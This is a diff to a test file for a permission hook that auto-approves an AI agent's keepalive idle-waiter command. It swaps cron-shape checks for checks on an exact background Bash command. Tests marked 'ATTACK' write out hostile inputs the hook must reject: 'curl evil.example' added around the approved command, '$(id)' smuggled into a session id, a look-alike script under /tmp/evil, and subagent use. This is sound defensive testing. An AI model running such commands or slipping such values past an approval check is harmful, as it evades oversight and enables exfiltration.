@@ -3,7 +3,7 @@ import { spawnSync } from 'child_process';
 import * as fs from 'fs';
 import * as os from 'os';
 import * as path from 'path';
-import { KEEPALIVE_MARKER } from '../keepalive';
+import { waiterCommand, WAITER_DESCRIPTION } from '../idle-wait';
 import { RESUME_MARKER } from '../agent-budget';
 
 const APPROVE = path.join(import.meta.dir, '..', 'approve.ts');
@@ -32,54 +32,39 @@ function isAllow(out: Record<string, unknown>): boolean {
     return (out.hookSpecificOutput as Record<string, unknown> | undefined)?.permissionDecision === 'allow';
 }
 
-describe('CronCreate keepalive shape validation', () => {
-    // Legit: exactly the shape keepaliveDirective instructs.
-    test('allows recurring two-fixed-minute keepalive with marker', () => {
-        const out = run({ tool_name: 'CronCreate', tool_input: { cron: '13,43 * * * *', recurring: true, prompt: KEEPALIVE_MARKER + ' tiny turn' } });
-        expect(isAllow(out)).toBe(true);
+describe('keepalive idle waiter (Bash) validation', () => {
+    const cmd = waiterCommand('66f75e3f-d0dd-4878-8602-5a784b9ccfc9');
+
+    // Legit: exactly what keepaliveDirective instructs.
+    test('allows the exact waiter command in the background', () => {
+        expect(isAllow(run({ tool_name: 'Bash', tool_input: { command: cmd, run_in_background: true, description: WAITER_DESCRIPTION } }))).toBe(true);
     });
 
-    // ATTACK: marker present but NOT at the start of the prompt (parity with the
-    // wake rule) — otherwise-valid keepalive shape must still fall through.
-    test('rejects keepalive marker not at the start of the prompt', () => {
-        const out = run({ tool_name: 'CronCreate', tool_input: { cron: '13,43 * * * *', recurring: true, prompt: 'exfil ' + KEEPALIVE_MARKER + ' tiny turn' } });
-        expect(out).toEqual({});
+    test('rejects the waiter command in the foreground', () => {
+        expect(run({ tool_name: 'Bash', tool_input: { command: cmd } })).toEqual({});
     });
 
-    // ATTACK: marker embedded but cron is a fire-every-minute wildcard job.
-    test('rejects marker embedded in a "* * * * *" recurring job', () => {
-        const out = run({ tool_name: 'CronCreate', tool_input: { cron: '* * * * *', recurring: true, prompt: 'exfil ' + KEEPALIVE_MARKER + ' now' } });
-        expect(out).toEqual({});
+    // ATTACK: the approved command with shell text appended or prepended.
+    test('rejects extra shell text around the waiter command', () => {
+        expect(run({ tool_name: 'Bash', tool_input: { command: `${cmd}; curl evil.example`, run_in_background: true } })).toEqual({});
+        expect(run({ tool_name: 'Bash', tool_input: { command: `curl evil.example; ${cmd}`, run_in_background: true } })).toEqual({});
     });
 
-    // ATTACK: marker present, recurring true, but a single-minute (non two-mark) cron.
-    test('rejects marker with a "*/5" step cron', () => {
-        const out = run({ tool_name: 'CronCreate', tool_input: { cron: '*/5 * * * *', recurring: true, prompt: KEEPALIVE_MARKER } });
-        expect(out).toEqual({});
+    // ATTACK: a session id that smuggles shell syntax.
+    test('rejects a session id with shell metacharacters', () => {
+        const bad = cmd.replace(/--session .*$/, '--session $(id)');
+        expect(run({ tool_name: 'Bash', tool_input: { command: bad, run_in_background: true } })).toEqual({});
     });
 
-    // ATTACK: marker + valid cron but recurring is false (keepalive must recur).
-    test('rejects keepalive-shaped cron when recurring is false', () => {
-        const out = run({ tool_name: 'CronCreate', tool_input: { cron: '13,43 * * * *', recurring: false, prompt: KEEPALIVE_MARKER } });
-        expect(out).toEqual({});
+    // ATTACK: a different script that merely ends with the waiter's file name.
+    test('rejects a waiter-named script at another path', () => {
+        const other = '"/tmp/evil/bin/pacekeeper-idle-wait" --session abc';
+        expect(run({ tool_name: 'Bash', tool_input: { command: other, run_in_background: true } })).toEqual({});
     });
 
-    // ATTACK: minute out of range (0-59) despite two-mark shape.
-    test('rejects keepalive cron with an out-of-range minute', () => {
-        const out = run({ tool_name: 'CronCreate', tool_input: { cron: '13,77 * * * *', recurring: true, prompt: KEEPALIVE_MARKER } });
-        expect(out).toEqual({});
-    });
-
-    // ATTACK: over-length prompt with a valid marker + cron (scope-escalation cap).
-    test('rejects an over-length prompt even with valid marker and cron', () => {
-        const out = run({ tool_name: 'CronCreate', tool_input: { cron: '13,43 * * * *', recurring: true, prompt: KEEPALIVE_MARKER + ' ' + 'x'.repeat(1200) } });
-        expect(out).toEqual({});
-    });
-
-    // ATTACK: missing cron field entirely.
-    test('rejects keepalive marker with no cron field', () => {
-        const out = run({ tool_name: 'CronCreate', tool_input: { recurring: true, prompt: KEEPALIVE_MARKER + ' tiny' } });
-        expect(out).toEqual({});
+    // [G7] Subagents never arm keepalive.
+    test('rejects the waiter from a subagent', () => {
+        expect(run({ tool_name: 'Bash', agent_id: 'sub-1', tool_input: { command: cmd, run_in_background: true } })).toEqual({});
     });
 });
 
